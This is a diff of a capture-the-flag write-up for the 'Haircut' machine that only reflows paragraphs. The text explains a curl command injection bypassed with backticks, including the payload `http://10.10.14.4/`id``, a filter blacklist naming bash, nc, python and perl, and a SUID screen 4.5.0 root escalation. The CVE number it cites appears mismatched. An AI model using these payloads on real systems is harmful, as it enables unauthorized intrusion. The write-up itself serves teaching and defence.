@@ -50,7 +50,9 @@ $ gobuster dir -u http://10.10.10.24 -w /usr/share/wordlists/dirb/common.txt -x 
 
 ## 0x02 · an errand boy who reads any address
 
-Type a URL into `exposed.php` and the page goes and fetches it, then shows you the result. Behind the curtain it is doing something almost charmingly naive. It builds a shell command by gluing your text onto the end of the word `curl`, roughly `curl <your text> 2>&1`, and runs the whole sentence. Picture a clerk you can send on errands, and the way you send him is by writing the errand on a slip and he reads the slip out loud to himself and does exactly what it says. If the slip says "go to this website," fine. The clerk never stops to ask whether you wrote one errand on the slip or three.
+Type a URL into `exposed.php` and the page goes and fetches it, then shows you the result. Behind the curtain it is doing something almost charmingly naive. It builds a shell command by gluing your text onto the end of the word `curl`, roughly `curl <your text> 2>&1`, and runs the whole sentence.
+
+Picture a clerk you can send on errands, and the way you send him is by writing the errand on a slip and he reads the slip out loud to himself and does exactly what it says. If the slip says "go to this website," fine. The clerk never stops to ask whether you wrote one errand on the slip or three.
 
 The reflex move is classic command injection. Tack a second command onto the first with a semicolon or a pipe and watch both run. So you try the obvious.
 
@@ -59,7 +61,9 @@ http://example.com; id
 http://example.com | id
 ```
 
-Both bounce. There is a filter on the input, and it is swatting away a specific list of dangerous characters and words before the command ever runs, things like `;`, `|`, `&`, `#`, the curly braces, and names like `bash`, `nc`, `python`, and `perl`. It is a blacklist, which means it is a list of knives someone thought to confiscate, and the entire problem with a list like that is the knife nobody thought of. Here the unguarded knife is the backtick. Backticks are command substitution. The shell runs whatever sits inside them first and pastes the output back into the line. The filter never checks for them.
+Both bounce. There is a filter on the input, and it is swatting away a specific list of dangerous characters and words before the command ever runs, things like `;`, `|`, `&`, `#`, the curly braces, and names like `bash`, `nc`, `python`, and `perl`.
+
+It is a blacklist, which means it is a list of knives someone thought to confiscate, and the entire problem with a list like that is the knife nobody thought of. Here the unguarded knife is the backtick. Backticks are command substitution. The shell runs whatever sits inside them first and pastes the output back into the line. The filter never checks for them.
 
 ```
 http://10.10.14.4/`id`
@@ -107,9 +111,13 @@ www-data@haircut:/$ find / -perm -4000 -type f 2>/dev/null
 ...
 ```
 
-A SUID bit means a program runs as whoever owns it, no matter who launches it. Think of it like a delivery van with the company's master key welded under the seat. The driver is a temp, but the van itself can open every door, so whatever the van is told to do, it does with the company's authority. Most of the SUID list here is the normal furniture, `passwd` and friends. The one that does not belong is `screen-4.5.0`. Somebody installed a specific, named version of `screen` and handed it the master key.
+A SUID bit means a program runs as whoever owns it, no matter who launches it. Think of it like a delivery van with the company's master key welded under the seat. The driver is a temp, but the van itself can open every door, so whatever the van is told to do, it does with the company's authority.
 
-That version is the tell. `screen` 4.5.0 carries CVE-2017-5186, a flaw in how it opens its log file when you use the `-L` logging flag. `screen` runs as root because of the SUID bit, and when it creates that log file it does so with root's authority but without checking whether you should be allowed to write to the path you named. So you point its logging at a file root would never let you touch, and root creates it for you, with your content inside. It is the errand-boy bug all over again, one rung up. A privileged program doing a write on your behalf and never asking whether the destination was any of your business.
+Most of the SUID list here is the normal furniture, `passwd` and friends. The one that does not belong is `screen-4.5.0`. Somebody installed a specific, named version of `screen` and handed it the master key.
+
+That version is the tell. `screen` 4.5.0 carries CVE-2017-5186, a flaw in how it opens its log file when you use the `-L` logging flag. `screen` runs as root because of the SUID bit, and when it creates that log file it does so with root's authority but without checking whether you should be allowed to write to the path you named.
+
+So you point its logging at a file root would never let you touch, and root creates it for you, with your content inside. It is the errand-boy bug all over again, one rung up. A privileged program doing a write on your behalf and never asking whether the destination was any of your business.
 
 ## 0x05 · forging a root shell out of a log
 
@@ -149,9 +157,13 @@ uid=0(root) gid=0(root) groups=0(root),33(www-data)
 
 ## 0x06 · the honest caveat
 
-Haircut is two confessions stacked on top of each other, and they are the same confession twice. The first is the web form. Nobody on that team set out to build a remote code execution hole. They built a convenience, a page that fetches a URL for you, and the bug was treating a powerful tool like a dumb pipe. `curl` is not a fetch button. It is a command-line program with dozens of flags, and the instant you let a stranger append text to it, you have handed them every one of those flags, including the one that writes files anywhere the web user can reach. The filter made it worse, not better, because a blacklist is a promise you cannot keep. It guards against the knives you imagined and waves through the one you forgot, which here was a single backtick.
+Haircut is two confessions stacked on top of each other, and they are the same confession twice. The first is the web form. Nobody on that team set out to build a remote code execution hole. They built a convenience, a page that fetches a URL for you, and the bug was treating a powerful tool like a dumb pipe. `curl` is not a fetch button.
 
-The privesc is the same shape in a uniform. A SUID program is a tiny window where your input gets to act with root's authority, and the only thing standing between that window and disaster is whether the program carefully checks every path and every argument before it acts. Old `screen` did not. It took the filename you handed it and wrote there as root, no questions, and that one missing question is the entire CVE. You cannot patch the human who pasted user input into a shell command, and you cannot blacklist your way to safety. The fix in both halves is the same boring discipline. Decide exactly what the input is allowed to be, and refuse everything else, instead of guessing at the long list of things it is not allowed to be.
+It is a command-line program with dozens of flags, and the instant you let a stranger append text to it, you have handed them every one of those flags, including the one that writes files anywhere the web user can reach. The filter made it worse, not better, because a blacklist is a promise you cannot keep. It guards against the knives you imagined and waves through the one you forgot, which here was a single backtick.
+
+The privesc is the same shape in a uniform. A SUID program is a tiny window where your input gets to act with root's authority, and the only thing standing between that window and disaster is whether the program carefully checks every path and every argument before it acts. Old `screen` did not. It took the filename you handed it and wrote there as root, no questions, and that one missing question is the entire CVE.
+
+You cannot patch the human who pasted user input into a shell command, and you cannot blacklist your way to safety. The fix in both halves is the same boring discipline. Decide exactly what the input is allowed to be, and refuse everything else, instead of guessing at the long list of things it is not allowed to be.
 
 ## 0x07 · outro
 
